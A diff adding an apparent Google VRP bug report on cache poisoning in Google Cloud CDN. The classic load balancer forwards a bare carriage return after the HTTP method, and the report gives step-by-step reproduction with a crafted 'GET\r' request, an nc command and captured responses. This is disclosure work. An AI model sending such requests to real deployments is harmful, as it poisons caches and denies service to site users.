@@ -1,0 +1,152 @@
+Summary: Google Cloud CDN, with the classic app LB, is vulnerable to cache poisoning when used with certain origin servers (inc. Lighttpd, Tornado, and FastHTTP) due to forwarding bare CRs after methods.
+
+Program: VRP
+
+URL: No URL
+
+Vulnerability type: Other
+
+Details
+**Summary:** Google Cloud CDN, with the classic app LB, is vulnerable to cache poisoning when used with certain origin servers (inc. Lighttpd, Tornado, and FastHTTP) due to forwarding bare CRs after methods.
+
+**Program:** Google VRP
+
+**URL:** https://cloud.google.com/cdn
+
+**Vulnerability type:** Caching
+
+### Details
+
+# The Bug in the Classic App LB
+
+Google Cloud Classic Application Load Balancer accepts and forwards carriage returns (i.e., `\r`, aka "bare CR") in the whitespace after the HTTP method. For example, a classic application LB, upon receiving request #1, would emit something like request #2:
+
+#### Request #1 (incoming to the LB)
+```
+GET\r / HTTP/1.1\r\n
+Host: whatever\r\n
+\r\n
+```
+
+#### Request #2 (outgoing from the LB)
+```
+GET\r / HTTP/1.1\r\n
+Host: whatever\r\n
+X-Cloud-Trace-Context: <some big number>\r\n
+Via: 1.1 google\r\n
+X-Forwarded-For: <some IPs>\r\n
+X-Forwarded-Proto: http\r\n
+Connection: Keep-Alive\r\n
+CDN-Loop: google\r\n
+\r\n
+```
+
+The HTTP RFCs are clear that this behavior is incorrect:
+> A sender MUST NOT generate a bare CR (a CR character not immediately followed by LF) within any protocol elements other than the content. A recipient of such a bare CR MUST consider that element to be invalid or replace each bare CR with SP before processing the element or forwarding the message.
+
+In other words, a recipient of a bare CR in this location has two choices:
+1. Replace it with a space
+2. Reject the message
+
+The classic application LB does neither, and instead forwards the bare CR as-is. Thus, for caching purposes, a method of `GET\r` is equivalent to `GET`.
+
+# Mechanism For Exploiting the Bug
+
+This bug can be used to poison the Google Cloud CDN cache when the following are true:
+1. Negative caching is enabled.
+2. The origin server behind the CDN does not respond 400 to requestts with methods suffixed with `\r`.
+3. The origin server behind the CDN considers methods suffixed with `\r` as distinct from their un-suffixed counterparts.
+
+It turns out that there are many such HTTP servers. Here are some examples:
+- [Tornado](https://github.com/tornadoweb/tornado)
+- [Lighttpd](https://www.lighttpd.net/)
+- [CherryPy](https://github.com/cherrypy/cherrypy)
+- [Libsoup](https://libsoup.org)
+- [Libevent](https://github.com/libevent/libevent/)
+
+# How to Exploit the Bug
+
+To reproduce the cache poisoning attack for yourself, do the following:
+1. Configure a Google Cloud Classic Application Load Balancer, and enable Cloud CDN with negative caching.
+2. Point the LB at port 80 on a machine you control with a publicly-routable IP.
+3. Start an instance of Lighttpd on that machine on port 80, with the server root set to `/var/www/html`. (This is the server root in the default configuration file. This step should thus be as simple as `apt -y install lighttpd && lighttpd -f /etc/lighttpd/lighttpd.conf`)
+4. Make a file called `index.html` in the server root, and put some data in it:
+```sh
+echo 'Hello world!' > /var/www/html/index.html
+```
+5. Send the following request to the LB:
+```
+GET /index.html HTTP/1.1\r\n
+Host: <your host name>\r\n
+\r\n
+```
+6. Observe that the server responds with the content of the file:
+```
+HTTP/1.1 200 OK\r\n
+Content-Type: text/html\r\n
+ETag: "1820227750"\r\n
+Last-Modified: Thu, 06 Jun 2024 23:52:45 GMT\r\n
+Content-Length: 13\r\n
+Accept-Ranges: bytes\r\n
+Date: Fri, 07 Jun 2024 00:28:15 GMT\r\n
+Server: lighttpd/1.4.74\r\n
+Via: 1.1 google\r\n
+\r\n
+Hello world!
+```
+7. Send the following request to the LB (this should poison the cache):
+```
+GET\r /index.html HTTP/1.1\r\n
+Host: <your host name>\r\n
+\r\n
+```
+8. Observe that the server responds 501, indicating that Lighttpd doesn't support the `GET\r` method:
+```
+HTTP/1.1 501 Not Implemented\r\n
+Content-Type: text/html\r\n
+Content-Length: 170\r\n
+Date: Fri, 07 Jun 2024 00:28:25 GMT\r\n
+Server: lighttpd/1.4.74\r\n
+Via: 1.1 google\r\n
+\r\n
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="UTF-8" />
+  <title>501 Not Implemented</title>
+ </head>
+ <body>
+  <h1>501 Not Implemented</h1>
+ </body>
+</html>
+```
+9. Try sending the first request again, and observe that it now also elicits a 501 response:
+```sh
+printf 'GET /index.html HTTP/1.1\r\nHost: whatever\r\n\r\n' | nc <your LB IP> <your LB port> 
+```
+```
+HTTP/1.1 501 Not Implemented\r\n
+Content-Length: 170\r\n
+Server: lighttpd/1.4.74\r\n
+Via: 1.1 google\r\n
+Date: Fri, 07 Jun 2024 00:31:54 GMT\r\n
+Content-Type: text/html\r\n
+Age: 4\r\n
+\r\n
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="UTF-8" />
+  <title>501 Not Implemented</title>
+ </head>
+ <body>
+  <h1>501 Not Implemented</h1>
+ </body>
+</html>
+```
+
+Thus, the cache has been poisoned.
+
+### Attack scenario
+
+An attacker can use this vulnerability to deny service to sites that use negative caching on the classic app. LB, paired with any of the servers listed earlier, such as Lighttpd.
